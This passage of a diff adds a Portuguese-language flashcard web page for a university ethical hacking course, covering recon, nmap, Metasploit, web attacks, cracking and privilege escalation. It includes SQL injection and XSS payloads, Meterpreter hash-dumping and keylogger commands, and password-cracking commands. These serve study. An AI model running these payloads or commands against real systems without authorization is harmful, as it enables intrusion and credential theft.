@@ -1,0 +1,627 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Flashcards · Ethical Hacking · Insper 2026.1</title>
+<style>
+  :root {
+    --red: #e8001c;
+    --black: #111;
+    --white: #f5f2ec;
+    --yellow: #f5c400;
+    --gray: #333;
+  }
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body {
+    font-family: 'Segoe UI', system-ui, sans-serif;
+    background: var(--black);
+    color: var(--white);
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+  }
+  header {
+    padding: 1rem 2rem;
+    border-bottom: 2px solid var(--red);
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    flex-wrap: wrap;
+    gap: 0.5rem;
+  }
+  header h1 { font-size: 1.1rem; font-weight: 700; letter-spacing: 0.05em; }
+  header h1 span { color: var(--red); }
+  #progress-text { font-size: 0.85rem; color: #aaa; }
+
+  /* Category filter */
+  #filter-bar {
+    padding: 0.75rem 2rem;
+    display: flex;
+    gap: 0.4rem;
+    flex-wrap: wrap;
+    background: #1a1a1a;
+    border-bottom: 1px solid #333;
+  }
+  .cat-btn {
+    background: #222;
+    border: 1px solid #444;
+    color: #ccc;
+    padding: 0.3rem 0.7rem;
+    border-radius: 20px;
+    font-size: 0.75rem;
+    cursor: pointer;
+    transition: all 0.15s;
+  }
+  .cat-btn:hover { border-color: var(--red); color: var(--white); }
+  .cat-btn.active { background: var(--red); border-color: var(--red); color: #fff; font-weight: 700; }
+
+  /* Main area */
+  main {
+    flex: 1;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 1.5rem;
+    gap: 1.5rem;
+  }
+
+  /* Card */
+  .card-scene {
+    width: 100%;
+    max-width: 680px;
+    height: 300px;
+    perspective: 1000px;
+    cursor: pointer;
+  }
+  .card-inner {
+    position: relative;
+    width: 100%;
+    height: 100%;
+    transform-style: preserve-3d;
+    transition: transform 0.5s cubic-bezier(0.4,0,0.2,1);
+  }
+  .card-scene.flipped .card-inner { transform: rotateY(180deg); }
+  .card-face {
+    position: absolute;
+    width: 100%;
+    height: 100%;
+    backface-visibility: hidden;
+    border-radius: 12px;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 2rem;
+    text-align: center;
+    gap: 0.75rem;
+  }
+  .card-front {
+    background: #1c1c1c;
+    border: 2px solid #333;
+  }
+  .card-back {
+    background: #1a0a0a;
+    border: 2px solid var(--red);
+    transform: rotateY(180deg);
+  }
+  .card-category {
+    font-size: 0.7rem;
+    font-weight: 700;
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+    color: var(--red);
+  }
+  .card-question {
+    font-size: 1.25rem;
+    font-weight: 600;
+    line-height: 1.4;
+  }
+  .card-hint {
+    font-size: 0.78rem;
+    color: #666;
+    margin-top: auto;
+  }
+  .card-answer {
+    font-size: 1rem;
+    line-height: 1.6;
+    color: var(--white);
+  }
+  .card-answer code {
+    background: #000;
+    color: var(--red);
+    padding: 0.15em 0.4em;
+    border-radius: 4px;
+    font-family: 'Courier New', monospace;
+    font-size: 0.9em;
+  }
+  .card-answer .tag {
+    display: inline-block;
+    background: #2a2a2a;
+    border: 1px solid #444;
+    padding: 0.1em 0.5em;
+    border-radius: 4px;
+    font-size: 0.85em;
+    margin: 0.1em;
+  }
+
+  /* Controls */
+  .controls {
+    display: flex;
+    gap: 1rem;
+    align-items: center;
+  }
+  .btn {
+    background: transparent;
+    border: 1px solid #444;
+    color: #ccc;
+    padding: 0.6rem 1.4rem;
+    border-radius: 8px;
+    font-size: 0.9rem;
+    cursor: pointer;
+    transition: all 0.15s;
+  }
+  .btn:hover { border-color: var(--white); color: var(--white); }
+  .btn.primary { background: var(--red); border-color: var(--red); color: #fff; font-weight: 700; }
+  .btn.primary:hover { background: #c0001a; }
+
+  /* Score buttons */
+  .score-btns {
+    display: flex;
+    gap: 0.6rem;
+    flex-wrap: wrap;
+    justify-content: center;
+  }
+  .score-btn {
+    padding: 0.5rem 1.1rem;
+    border-radius: 8px;
+    border: none;
+    font-size: 0.85rem;
+    font-weight: 700;
+    cursor: pointer;
+    transition: transform 0.1s;
+  }
+  .score-btn:active { transform: scale(0.96); }
+  .score-btn.wrong  { background: #c0001a; color: #fff; }
+  .score-btn.hard   { background: #b57000; color: #fff; }
+  .score-btn.good   { background: #1a6b3c; color: #fff; }
+  .score-btn.easy   { background: #0a4a8a; color: #fff; }
+
+  /* Progress bar */
+  .progress-bar-wrap {
+    width: 100%;
+    max-width: 680px;
+    background: #222;
+    border-radius: 4px;
+    height: 6px;
+  }
+  .progress-bar-fill {
+    height: 100%;
+    background: var(--red);
+    border-radius: 4px;
+    transition: width 0.3s;
+  }
+
+  /* Stats panel */
+  #stats {
+    font-size: 0.8rem;
+    color: #666;
+    display: flex;
+    gap: 1.5rem;
+    flex-wrap: wrap;
+    justify-content: center;
+  }
+  #stats span { color: #999; }
+  #stats strong { color: var(--white); }
+
+  /* Completion */
+  #completion {
+    display: none;
+    flex-direction: column;
+    align-items: center;
+    gap: 1.5rem;
+    text-align: center;
+    max-width: 500px;
+  }
+  #completion h2 { font-size: 2rem; color: var(--red); }
+  #completion p { color: #aaa; line-height: 1.6; }
+
+  /* Keyboard hint */
+  .kbd-hint {
+    font-size: 0.72rem;
+    color: #555;
+    text-align: center;
+  }
+  .kbd-hint kbd {
+    background: #2a2a2a;
+    border: 1px solid #444;
+    border-radius: 3px;
+    padding: 0.1em 0.4em;
+    font-size: 0.9em;
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <h1>Ethical Hacking · <span>Insper 2026.1</span></h1>
+  <div id="progress-text">Carregando...</div>
+</header>
+
+<div id="filter-bar"></div>
+
+<main id="main-area">
+  <div class="progress-bar-wrap">
+    <div class="progress-bar-fill" id="progress-bar" style="width:0%"></div>
+  </div>
+
+  <div class="card-scene" id="card-scene" onclick="flipCard()">
+    <div class="card-inner" id="card-inner">
+      <div class="card-face card-front" id="card-front">
+        <div class="card-category" id="card-cat"></div>
+        <div class="card-question" id="card-q"></div>
+        <div class="card-hint">clique para revelar resposta</div>
+      </div>
+      <div class="card-face card-back" id="card-back">
+        <div class="card-category" id="card-cat-b"></div>
+        <div class="card-answer" id="card-a"></div>
+      </div>
+    </div>
+  </div>
+
+  <div class="score-btns" id="score-btns" style="display:none">
+    <button class="score-btn wrong" onclick="rate(0)">Errei</button>
+    <button class="score-btn hard"  onclick="rate(1)">Difícil</button>
+    <button class="score-btn good"  onclick="rate(2)">Sabia</button>
+    <button class="score-btn easy"  onclick="rate(3)">Fácil</button>
+  </div>
+
+  <div class="controls">
+    <button class="btn" onclick="prevCard()">← Anterior</button>
+    <button class="btn primary" onclick="nextCard()">Próximo →</button>
+    <button class="btn" onclick="shuffleDeck()">Embaralhar</button>
+  </div>
+
+  <div id="stats">
+    <span>Errei: <strong id="stat-wrong">0</strong></span>
+    <span>Difícil: <strong id="stat-hard">0</strong></span>
+    <span>Sabia: <strong id="stat-good">0</strong></span>
+    <span>Fácil: <strong id="stat-easy">0</strong></span>
+  </div>
+
+  <div class="kbd-hint">
+    <kbd>Espaço</kbd> virar &nbsp; <kbd>→</kbd> próximo &nbsp; <kbd>←</kbd> anterior &nbsp;
+    <kbd>1</kbd> Errei &nbsp; <kbd>2</kbd> Difícil &nbsp; <kbd>3</kbd> Sabia &nbsp; <kbd>4</kbd> Fácil
+  </div>
+
+  <div id="completion">
+    <h2>Rodada Completa!</h2>
+    <p id="completion-msg"></p>
+    <button class="btn primary" onclick="restart()">Recomeçar</button>
+    <button class="btn" onclick="restartWrong()">Só os que errei</button>
+  </div>
+</main>
+
+<script>
+const ALL_CARDS = [
+  // ─── CAP 01 · INTRODUÇÃO ───
+  {cat:"01 · Intro", q:"O que é a Tríade CIA?", a:"<strong>C</strong>onfidencialidade – acesso só por autorizados<br><strong>I</strong>ntegridade – dados não alterados sem autorização<br><strong>A</strong>vailability – sistemas disponíveis quando necessário"},
+  {cat:"01 · Intro", q:"Qual violação compromete a <em>Confidencialidade</em>?", a:"Vazamento de banco de dados de senhas (acesso não autorizado a dados privados)."},
+  {cat:"01 · Intro", q:"Qual violação compromete a <em>Integridade</em>?", a:"Modificação de registros financeiros por um atacante."},
+  {cat:"01 · Intro", q:"Qual violação compromete a <em>Disponibilidade</em>?", a:"Ataque DDoS derrubando um e-commerce."},
+  {cat:"01 · Intro", q:"Diferença entre <strong>White Hat</strong>, <strong>Black Hat</strong> e <strong>Grey Hat</strong>", a:"<span class='tag'>White Hat</span> Hacker ético, autorizado.<br><span class='tag'>Black Hat</span> Atacante malicioso, sem autorização.<br><span class='tag'>Grey Hat</span> Sem autorização, mas sem intenção diretamente maliciosa."},
+  {cat:"01 · Intro", q:"O que é um <strong>Script Kiddie</strong>?", a:"Usa ferramentas prontas sem entender o funcionamento. Exemplo: adolescente usando exploit pronto."},
+  {cat:"01 · Intro", q:"O que é um <strong>Hacktivista</strong>?", a:"Hacker com motivação política ou social. Exemplo: ataques DDoS a sites governamentais."},
+  {cat:"01 · Intro", q:"O que é um hacker <strong>State-sponsored</strong>?", a:"Apoiado por governo/nação. Realiza APTs (Advanced Persistent Threats)."},
+  {cat:"01 · Intro", q:"Quais são as 5 fases do Pentesting?", a:"1. <strong>Reconhecimento</strong> – coleta de info<br>2. <strong>Scanning</strong> – descoberta de hosts/portas<br>3. <strong>Exploração</strong> – ataque às vulnerabilidades<br>4. <strong>Pós-exploração</strong> – persistência e escalação<br>5. <strong>Relatório</strong> – documentação dos achados"},
+  {cat:"01 · Intro", q:"Ferramentas usadas na fase de <strong>Reconhecimento</strong>", a:"WHOIS, Google Dorks, theHarvester, Shodan"},
+  {cat:"01 · Intro", q:"Ferramentas usadas na fase de <strong>Scanning</strong>", a:"Nmap, Nessus, OpenVAS, Nikto"},
+  {cat:"01 · Intro", q:"Ferramentas usadas na fase de <strong>Exploração</strong>", a:"Metasploit, Burp Suite, SQLMap"},
+  {cat:"01 · Intro", q:"Ferramentas usadas na fase de <strong>Pós-exploração</strong>", a:"Meterpreter, Mimikatz, LinPEAS"},
+  {cat:"01 · Intro", q:"Diferença entre <strong>Black Box</strong>, <strong>White Box</strong> e <strong>Grey Box</strong> pentest", a:"<span class='tag'>Black Box</span> Só o alvo (URL/IP) – simula atacante externo.<br><span class='tag'>White Box</span> Acesso total (código, credenciais) – auditoria interna.<br><span class='tag'>Grey Box</span> Credenciais de usuário comum – simula insider."},
+  {cat:"01 · Intro", q:"O que é o framework <strong>PTES</strong>?", a:"Penetration Testing Execution Standard. Framework aberto com as 7 fases de um pentest profissional."},
+  {cat:"01 · Intro", q:"O que é o <strong>MITRE ATT&CK</strong>?", a:"Base de conhecimento de táticas, técnicas e procedimentos (TTPs) de atacantes reais."},
+  {cat:"01 · Intro", q:"Por que pentest sem contrato é crime?", a:"É obrigatório assinar contrato com escopo, janela de tempo, IPs autorizados e cláusula de confidencialidade antes de qualquer teste."},
+
+  // ─── CAP 02 · RECONHECIMENTO ───
+  {cat:"02 · Recon", q:"Diferença entre reconhecimento <strong>passivo</strong> e <strong>ativo</strong>", a:"<strong>Passivo</strong>: sem enviar pacotes ao alvo (WHOIS, Google Dorks, Shodan, DNS público).<br><strong>Ativo</strong>: com envio de pacotes (traceroute, banner grabbing, port scan)."},
+  {cat:"02 · Recon", q:"O que o <strong>WHOIS</strong> revela?", a:"Proprietário do domínio, e-mails de contato, nameservers e datas de registro."},
+  {cat:"02 · Recon", q:"Comando WHOIS", a:"<code>whois alvo.com.br</code>"},
+  {cat:"02 · Recon", q:"Comandos DNS para reconhecimento passivo", a:"<code>dig alvo.com.br ANY</code><br><code>nslookup -type=MX alvo.com.br</code>"},
+  {cat:"02 · Recon", q:"Google Dork: listar arquivos PDF confidenciais", a:"<code>filetype:pdf \"confidencial\" site:alvo.com.br</code>"},
+  {cat:"02 · Recon", q:"Google Dork: encontrar página de login admin", a:"<code>inurl:admin login</code>"},
+  {cat:"02 · Recon", q:"Google Dork: encontrar diretórios de backup", a:"<code>intitle:\"index of\" /backup</code>"},
+  {cat:"02 · Recon", q:"O que é o <strong>Shodan</strong>?", a:"Mecanismo de busca que indexa dispositivos conectados à internet: câmeras, servidores, IoT, SCADA."},
+  {cat:"02 · Recon", q:"O que é o <strong>theHarvester</strong>?", a:"Coleta e-mails, subdomínios e IPs a partir de fontes públicas.<br><code>theHarvester -d alvo.com.br -b google,linkedin</code>"},
+  {cat:"02 · Recon", q:"O que é <strong>Banner Grabbing</strong>?", a:"Coletar informações do serviço (nome, versão) conectando-se à porta.<br><code>nc -v alvo.com.br 80</code><br><code>curl -I http://alvo.com.br</code>"},
+  {cat:"02 · Recon", q:"Para que serve o <strong>traceroute</strong>?", a:"Mapeia os saltos (hops) entre a máquina do atacante e o alvo.<br><code>traceroute alvo.com.br</code>"},
+
+  // ─── CAP 03 · SCANNING ───
+  {cat:"03 · Scanning", q:"<code>nmap -sn 192.168.1.0/24</code> — o que faz?", a:"Host discovery (ping scan). Descobre quais hosts estão ativos na rede."},
+  {cat:"03 · Scanning", q:"<code>nmap -sS &lt;alvo&gt;</code> — o que faz e por que é furtivo?", a:"TCP SYN scan (half-open). Não completa o three-way handshake: envia SYN, recebe SYN/ACK, manda RST. Firewalls antigos não logam conexões incompletas."},
+  {cat:"03 · Scanning", q:"<code>nmap -sT &lt;alvo&gt;</code> — diferença do SYN scan?", a:"TCP Connect scan: completa o handshake (SYN→SYN/ACK→ACK). Mais fácil de detectar em logs. Usado sem privilégios de root."},
+  {cat:"03 · Scanning", q:"<code>nmap -sU &lt;alvo&gt;</code> — quando usar?", a:"UDP scan. Para serviços UDP: DNS (53), SNMP (161), DHCP (67/68)."},
+  {cat:"03 · Scanning", q:"<code>nmap -sV &lt;alvo&gt;</code> — o que faz?", a:"Detecção de versão dos serviços. Identifica software e versão em cada porta aberta."},
+  {cat:"03 · Scanning", q:"<code>nmap -O &lt;alvo&gt;</code> — o que faz?", a:"Detecção de sistema operacional (OS fingerprinting)."},
+  {cat:"03 · Scanning", q:"<code>nmap -sC &lt;alvo&gt;</code> — o que faz?", a:"Executa scripts padrão NSE para enumeração automatizada."},
+  {cat:"03 · Scanning", q:"<code>nmap -A &lt;alvo&gt;</code> — o que faz?", a:"Scan agressivo: OS + versão + scripts + traceroute. Scan completo em um comando."},
+  {cat:"03 · Scanning", q:"<code>nmap -Pn &lt;alvo&gt;</code> — quando usar?", a:"Pula host discovery. Quando o host bloqueia ICMP/ping."},
+  {cat:"03 · Scanning", q:"Como fazer scan de todas as portas TCP com nmap?", a:"<code>nmap -p 1-65535 &lt;alvo&gt;</code>"},
+  {cat:"03 · Scanning", q:"Como salvar output do nmap para importar no Metasploit?", a:"<code>nmap -oX resultado.xml &lt;alvo&gt;</code><br>Depois: <code>db_import resultado.xml</code> no msfconsole."},
+  {cat:"03 · Scanning", q:"Porta e ferramenta para enumerar <strong>SMB</strong>", a:"Porta 445 · <code>enum4linux</code>, <code>smbclient</code><br>Enumera: compartilhamentos, usuários, políticas de grupo."},
+  {cat:"03 · Scanning", q:"Porta e ferramenta para enumerar <strong>HTTP/HTTPS</strong>", a:"Portas 80/443 · Nikto, dirb, gobuster<br>Enumera: diretórios, arquivos sensíveis, versões."},
+  {cat:"03 · Scanning", q:"Porta e ferramenta para enumerar <strong>DNS</strong>", a:"Porta 53 · dig, dnsrecon, fierce<br>Enumera: zone transfers, subdomínios."},
+  {cat:"03 · Scanning", q:"Porta e ferramenta para enumerar <strong>SNMP</strong>", a:"Porta 161 · snmpwalk, onesixtyone<br>Enumera: info de rede, processos, usuários."},
+  {cat:"03 · Scanning", q:"Porta e ferramenta para enumerar <strong>LDAP</strong>", a:"Porta 389 · ldapsearch<br>Enumera: estrutura do Active Directory."},
+  {cat:"03 · Scanning", q:"Comando <code>enum4linux</code> básico", a:"<code>enum4linux -a 10.10.10.5</code><br>Extrai usuários, compartilhamentos, políticas de senha via SMB."},
+
+  // ─── CAP 04 · EXPLORAÇÃO ───
+  {cat:"04 · Exploração", q:"Fluxo básico do <strong>Metasploit</strong>", a:"<code>msfconsole</code> → <code>search &lt;termo&gt;</code> → <code>use &lt;módulo&gt;</code> → <code>show options</code> → <code>set RHOST &lt;IP&gt;</code> → <code>set LHOST &lt;IP&gt;</code> → <code>set payload &lt;payload&gt;</code> → <code>exploit</code>"},
+  {cat:"04 · Exploração", q:"<code>search eternalblue</code> no Metasploit faz o quê?", a:"Busca módulos por nome ou CVE. Retorna exploits relacionados ao EternalBlue (MS17-010)."},
+  {cat:"04 · Exploração", q:"O que é <code>RHOST</code> vs <code>LHOST</code> no Metasploit?", a:"<code>RHOST</code> = IP do alvo (Remote Host).<br><code>LHOST</code> = IP do atacante (para onde o reverse shell conecta)."},
+  {cat:"04 · Exploração", q:"<code>check</code> no Metasploit — o que faz?", a:"Verifica se o alvo é vulnerável sem executar o exploit."},
+  {cat:"04 · Exploração", q:"Diferença entre <strong>Bind Shell</strong> e <strong>Reverse Shell</strong>", a:"<span class='tag'>Bind Shell</span> Alvo abre porta e espera conexão. Usado sem firewall bloqueando.<br><span class='tag'>Reverse Shell</span> Alvo conecta de volta ao atacante. Bypasseia firewalls que bloqueiam incoming."},
+  {cat:"04 · Exploração", q:"O que é o <strong>Meterpreter</strong>?", a:"Payload avançado do Metasploit. Roda inteiramente em memória (sem tocar o disco), oferece comandos poderosos."},
+  {cat:"04 · Exploração", q:"Meterpreter: <code>sysinfo</code>", a:"Retorna informações do sistema: OS, hostname, arquitetura."},
+  {cat:"04 · Exploração", q:"Meterpreter: <code>getuid</code>", a:"Mostra o usuário atual no alvo."},
+  {cat:"04 · Exploração", q:"Meterpreter: <code>hashdump</code>", a:"Extrai hashes de senha (requer privilégios de admin/SYSTEM)."},
+  {cat:"04 · Exploração", q:"Meterpreter: <code>getsystem</code>", a:"Tenta escalar para SYSTEM/root automaticamente."},
+  {cat:"04 · Exploração", q:"Meterpreter: <code>migrate &lt;PID&gt;</code>", a:"Migra o processo do Meterpreter para outro processo (mais estável/oculto)."},
+  {cat:"04 · Exploração", q:"Meterpreter: <code>keyscan_start</code> e <code>keyscan_dump</code>", a:"Ativa e descarrega keylogger no alvo."},
+  {cat:"04 · Exploração", q:"O que é um <strong>Buffer Overflow</strong>?", a:"Dados escritos em buffer excedem seu tamanho alocado, sobrescrevendo áreas de memória adjacentes, inclusive o <strong>endereço de retorno</strong>."},
+  {cat:"04 · Exploração", q:"O que é um <strong>NOP Sled</strong> (<code>\\x90</code>)?", a:"Sequência de instruções no-operation. Serve de pista de pouso para o shellcode, aumentando a probabilidade de execução."},
+  {cat:"04 · Exploração", q:"O que é um <strong>Encoder</strong> no contexto de exploits?", a:"Ofusca o shellcode para evitar detecção por IDS/IPS e eliminar bad characters."},
+
+  // ─── CAP 05 · WEB ───
+  {cat:"05 · Web", q:"O que é <strong>SQL Injection</strong>?", a:"Dados fornecidos pelo usuário são inseridos diretamente em uma query SQL sem sanitização."},
+  {cat:"05 · Web", q:"Como testar se um campo é vulnerável a SQLi?", a:"Inserir aspas simples <code>'</code> — se causar erro de sintaxe SQL, o campo é vulnerável."},
+  {cat:"05 · Web", q:"SQLi: payload <strong>In-band clássica</strong>", a:"<code>1 OR 1=1</code> — resultado visível na página."},
+  {cat:"05 · Web", q:"SQLi: payload <strong>UNION-based</strong>", a:"<code>1 UNION SELECT username,password FROM users--</code><br>O número de colunas do UNION deve ser igual ao SELECT original."},
+  {cat:"05 · Web", q:"Como descobrir número de colunas para UNION SELECT?", a:"<code>ORDER BY 1</code>, <code>ORDER BY 2</code>… até dar erro. Esse é o limite."},
+  {cat:"05 · Web", q:"SQLi: <strong>Blind Boolean-based</strong>", a:"Não mostra resultado, mas comportamento da página muda.<br><code>1 AND 1=1</code> (true) vs <code>1 AND 1=2</code> (false)"},
+  {cat:"05 · Web", q:"SQLi: <strong>Blind Time-based</strong>", a:"Mede tempo de resposta para inferir dados.<br><code>1; WAITFOR DELAY '0:0:5'--</code>"},
+  {cat:"05 · Web", q:"Diferença entre XSS <strong>Reflected</strong>, <strong>Stored</strong> e <strong>DOM-based</strong>", a:"<span class='tag'>Reflected</span> Payload via URL, não persiste.<br><span class='tag'>Stored</span> Gravado no servidor, persiste para todos.<br><span class='tag'>DOM-based</span> Manipula DOM sem passar pelo servidor."},
+  {cat:"05 · Web", q:"Payload clássico de teste XSS", a:"<code>&lt;script&gt;alert('XSS')&lt;/script&gt;</code>"},
+  {cat:"05 · Web", q:"O que é <strong>CSRF</strong>?", a:"Cross-Site Request Forgery: força o navegador da vítima (já autenticada) a executar ações não intencionais. Explora a confiança do site no navegador, <strong>não injeta código</strong>."},
+  {cat:"05 · Web", q:"Defesas contra CSRF", a:"Tokens anti-CSRF, verificação dos headers Referer/Origin, cookies <code>SameSite</code>."},
+  {cat:"05 · Web", q:"O que é <strong>Session Hijacking</strong>?", a:"Atacante obtém o token/cookie de sessão de um usuário autenticado e o reutiliza para se passar por ele."},
+  {cat:"05 · Web", q:"Como o Session Hijacking pode ocorrer?", a:"• Sniffing de tráfego HTTP não criptografado<br>• XSS roubando <code>document.cookie</code><br>• Tokens previsíveis (timestamp/sequenciais)<br>• Session fixation"},
+  {cat:"05 · Web", q:"Funções do <strong>Burp Suite</strong> que mais caem", a:"<span class='tag'>Proxy/Intercept</span> Intercepta e modifica requisições HTTP.<br><span class='tag'>Repeater</span> Reenvia requisições modificadas.<br><span class='tag'>Intruder</span> Automatiza ataques com payloads."},
+  {cat:"05 · Web", q:"Para que serve o <strong>SQLMap</strong>?", a:"Automatiza ataques de SQL Injection: detecta e explora SQLi em parâmetros."},
+  {cat:"05 · Web", q:"Para que serve o <strong>Nikto</strong>?", a:"Scanner de vulnerabilidades em servidores web: detecta versões desatualizadas, configs inseguras."},
+  {cat:"05 · Web", q:"Para que serve <strong>dirb/gobuster</strong>?", a:"Brute force de diretórios e arquivos web usando wordlists para descobrir paths ocultos."},
+
+  // ─── CAP 06 · REDE ───
+  {cat:"06 · Rede", q:"Como funciona o <strong>ARP Spoofing</strong>?", a:"Atacante envia respostas ARP falsas associando seu MAC ao IP do gateway. Todo tráfego da vítima é redirecionado pelo atacante → Man-in-the-Middle (MitM)."},
+  {cat:"06 · Rede", q:"Ferramentas para ARP Spoofing", a:"arpspoof (dsniff), Ettercap, Bettercap"},
+  {cat:"06 · Rede", q:"Defesas contra ARP Spoofing", a:"Static ARP entries, Dynamic ARP Inspection (DAI), VLAN segregation."},
+  {cat:"06 · Rede", q:"Como funciona o <strong>SYN Flood</strong>?", a:"Atacante envia milhares de pacotes SYN com IPs de origem falsificados. Servidor aloca recursos para conexões semi-abertas e nunca recebe o ACK, esgotando a tabela de conexões."},
+  {cat:"06 · Rede", q:"Defesas contra SYN Flood", a:"SYN cookies, rate limiting, firewalls stateful, CDN/DDoS protection (Cloudflare, AWS Shield)."},
+  {cat:"06 · Rede", q:"O que é <strong>DNS Cache Poisoning</strong>?", a:"Injeta registros DNS falsos no cache de um resolver, redirecionando domínios legítimos para IPs maliciosos."},
+  {cat:"06 · Rede", q:"O que é <strong>DNS Amplification</strong>?", a:"Queries DNS com IP de origem da vítima são enviadas a resolvers abertos; a resposta (muito maior) volta à vítima, amplificando o volume de tráfego."},
+  {cat:"06 · Rede", q:"Diferença entre <strong>Wireshark</strong>, <strong>tcpdump</strong> e <strong>tshark</strong>", a:"<span class='tag'>Wireshark</span> GUI – análise detalhada com filtros visuais.<br><span class='tag'>tcpdump</span> CLI – captura em servidores sem GUI.<br><span class='tag'>tshark</span> CLI – versão CLI do Wireshark para automação."},
+  {cat:"06 · Rede", q:"Capturar tráfego HTTP com tcpdump", a:"<code>tcpdump -i eth0 port 80 -A</code><br><code>tcpdump -i eth0 -w captura.pcap</code>"},
+
+  // ─── CAP 07 · CRIPTOGRAFIA ───
+  {cat:"07 · Cripto", q:"Diferença entre criptografia <strong>simétrica</strong> e <strong>assimétrica</strong>", a:"<span class='tag'>Simétrica</span> Uma chave compartilhada. Rápida. Algoritmos: AES, 3DES, ChaCha20. Problema: como distribuir com segurança?<br><span class='tag'>Assimétrica</span> Par de chaves pública+privada. Mais lenta. Algoritmos: RSA, ECC, Diffie-Hellman."},
+  {cat:"07 · Cripto", q:"Como funciona a <strong>Assinatura Digital</strong>?", a:"1. Remetente calcula o hash do documento.<br>2. Cifra o hash com sua <strong>chave privada</strong> → assinatura.<br>3. Destinatário decifra com a <strong>chave pública</strong> do remetente.<br>4. Compara hash recebido com hash recalculado."},
+  {cat:"07 · Cripto", q:"Privada para assinar ou cifrar?", a:"Para <strong>assinar</strong>: usa-se a chave <strong>privada</strong> do remetente.<br>Para <strong>cifrar</strong>: usa-se a chave <strong>pública</strong> do destinatário."},
+  {cat:"07 · Cripto", q:"Identificar hash <strong>MD5</strong> pelo tamanho", a:"32 chars hex. Ex: <code>5f4dcc3b5aa765d61d8327deb882cf99</code><br>Status: quebrado, colisões conhecidas. Não usar."},
+  {cat:"07 · Cripto", q:"Identificar hash <strong>SHA-1</strong> pelo tamanho", a:"40 chars hex.<br>Status: quebrado, depreciado."},
+  {cat:"07 · Cripto", q:"Identificar hash <strong>SHA-256</strong> pelo tamanho", a:"64 chars hex.<br>Status: seguro, recomendado."},
+  {cat:"07 · Cripto", q:"Identificar hash <strong>bcrypt</strong>", a:"Começa com <code>$2a$</code>, <code>$2b$</code> ou <code>$2y$</code>.<br>Variável (com salt). Ideal para senhas."},
+  {cat:"07 · Cripto", q:"Identificar hash <strong>SHA-512</strong> (Linux shadow)", a:"Começa com <code>$6$</code>. 128 chars hex."},
+  {cat:"07 · Cripto", q:"Ferramentas de <strong>cracking de senhas</strong>", a:"<span class='tag'>John the Ripper</span> CPU · dicionário e brute force (hashes /etc/shadow, NTLM).<br><span class='tag'>Hashcat</span> GPU · cracking massivo, muito mais rápido.<br><span class='tag'>Hydra</span> Online · brute force de serviços de rede (SSH, FTP, HTTP)."},
+  {cat:"07 · Cripto", q:"Comando <strong>John the Ripper</strong> básico", a:"<code>john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt</code>"},
+  {cat:"07 · Cripto", q:"Comando <strong>Hashcat</strong> MD5 + dicionário", a:"<code>hashcat -m 0 -a 0 hash.txt rockyou.txt</code>"},
+
+  // ─── CAP 08 · MALWARE ───
+  {cat:"08 · Malware", q:"Diferença entre <strong>Vírus</strong>, <strong>Worm</strong> e <strong>Trojan</strong>", a:"<span class='tag'>Vírus</span> Anexa-se a programas; <strong>requer interação do usuário</strong> para se propagar.<br><span class='tag'>Worm</span> Autorreplicante; <strong>propaga-se sozinho</strong> pela rede sem interação.<br><span class='tag'>Trojan</span> Disfarça-se de software legítimo; <strong>não se replica</strong>."},
+  {cat:"08 · Malware", q:"O que é um <strong>Ransomware</strong>?", a:"Criptografa dados e exige resgate. Propagação: phishing, exploit kits, RDP exposto."},
+  {cat:"08 · Malware", q:"O que é um <strong>Rootkit</strong>?", a:"Esconde-se no kernel/boot para manter acesso persistente. Dificílimo de detectar."},
+  {cat:"08 · Malware", q:"O que é um <strong>Keylogger</strong>?", a:"Registra teclas digitadas. Propagação: Trojan, acesso físico."},
+  {cat:"08 · Malware", q:"Diferença entre <strong>Phishing</strong> e <strong>Spear Phishing</strong>", a:"<span class='tag'>Phishing</span> E-mail genérico fraudulento para coletar credenciais.<br><span class='tag'>Spear Phishing</span> Direcionado a pessoa/organização específica com informações personalizadas."},
+  {cat:"08 · Malware", q:"O que é <strong>Whaling</strong>?", a:"Spear phishing direcionado a executivos (CEO, CFO, CTO)."},
+  {cat:"08 · Malware", q:"O que é <strong>Vishing</strong>?", a:"Phishing por voz (ligação telefônica)."},
+  {cat:"08 · Malware", q:"O que é <strong>Smishing</strong>?", a:"Phishing por SMS (mensagem de texto)."},
+  {cat:"08 · Malware", q:"O que é <strong>Pretexting</strong>?", a:"Criação de cenário falso para obter informações da vítima."},
+  {cat:"08 · Malware", q:"O que é <strong>Baiting</strong>?", a:"Deixar mídia infectada (pen drive USB) em local estratégico esperando a vítima conectar."},
+  {cat:"08 · Malware", q:"O que é <strong>Tailgating</strong>?", a:"Entrar em área restrita seguindo alguém autorizado (ataque físico)."},
+  {cat:"08 · Malware", q:"O que é <strong>Dumpster Diving</strong>?", a:"Vasculhar lixo em busca de informações sensíveis."},
+  {cat:"08 · Malware", q:"O que é <strong>Shoulder Surfing</strong>?", a:"Espiar alguém digitando senha por cima do ombro."},
+
+  // ─── CAP 09 · PÓS-EXPLORAÇÃO ───
+  {cat:"09 · Pós-Exp", q:"Vetores de escalação de privilégios Linux: <strong>SUID binaries</strong>", a:"Binários com bit SUID executam como root.<br><code>find / -perm -4000 -type f 2>/dev/null</code>"},
+  {cat:"09 · Pós-Exp", q:"Vetores de escalação: <strong>sudo misconfig</strong>", a:"Comandos permitidos sem senha via sudo.<br><code>sudo -l</code>"},
+  {cat:"09 · Pós-Exp", q:"Vetores de escalação: <strong>Cron jobs</strong>", a:"Tarefas agendadas executando como root com permissões inseguras.<br><code>cat /etc/crontab; ls -la /etc/cron.*</code>"},
+  {cat:"09 · Pós-Exp", q:"Vetores de escalação: <strong>Kernel exploits</strong>", a:"Explorar vulnerabilidades no kernel.<br><code>uname -r</code> (ver versão)"},
+  {cat:"09 · Pós-Exp", q:"Vetores de escalação: <strong>Writable /etc/passwd</strong>", a:"Se gravável, adicionar usuário root.<br><code>ls -la /etc/passwd</code>"},
+  {cat:"09 · Pós-Exp", q:"Vetores de escalação: <strong>Capabilities</strong>", a:"Binários com capabilities especiais.<br><code>getcap -r / 2>/dev/null</code>"},
